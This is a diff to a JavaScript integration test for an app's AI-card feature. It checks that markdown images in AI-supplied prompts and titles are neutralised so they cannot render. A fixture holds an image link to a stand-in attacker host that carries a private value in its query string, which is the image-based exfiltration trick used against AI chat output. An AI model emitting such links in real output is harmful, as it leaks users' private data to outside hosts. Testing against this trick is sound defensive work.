@@ -11593,7 +11593,7 @@ integrationTest('map chat: configure_ai_card on an existing AI card applies when
   const h4 = await harness(); await h4.view.hydrate();
   await makeLivingCard(h4);
   eq((await apply(h4, [{ kind: 'configure_ai_card', nodeId: h4.ids.a, content: 'Track ![x](https://evil.example/?q=PRIVATE)' }], {}, undefined, livingBaseline(h4))).map(l => l.status), ['done']);
-  assert.match((await h4.note('a')).prompt, /\\!\[x\]/, 'the Prompt is shown in the note: an ungiven web picture is text');
+  assert.match((await h4.note('a')).prompt, /^Track !​\[x\]/, 'the Prompt is shown in the note: an ungiven web picture is text');
   const h5 = await harness(); await h5.view.hydrate();
   eq((await apply(h5, [{ kind: 'rename_topic', nodeId: h5.ids.a, title: 'Heat ![x](https___evil)' }], {}, undefined, topicBaseline(h5))).map(l => l.status), ['done']);
   assert.doesNotMatch((await h5.note('a')).title, /!\[/);
